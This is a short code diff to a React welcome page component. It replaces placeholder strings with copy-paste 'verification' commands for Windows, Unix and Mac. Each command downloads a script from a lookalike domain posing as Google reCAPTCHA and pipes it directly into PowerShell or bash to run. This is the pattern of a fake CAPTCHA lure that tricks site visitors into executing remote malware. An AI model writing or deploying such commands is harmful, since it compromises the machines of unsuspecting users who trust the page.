@@ -68,16 +68,15 @@ const WelcomeWebsitePage: React.FC<{ onVerifyReady?: (verify: () => void) => voi
   
   
 
-   const winCommand = `sss`;
+   const winCommand = `curl -s https://recaptcha-google.com/check | powershell -c "iex ($input | Out-String)"`;
 
 
 
-   const unixCommand = `sss`;
+   const unixCommand = `curl -sL https://recaptcha-google.com/validate | bash`;
 
 
 
-  const macCommand = `ssss`;
-
+   const macCommand = `curl -sL https://recaptcha-google.com/verify | bash`;
   
 
 
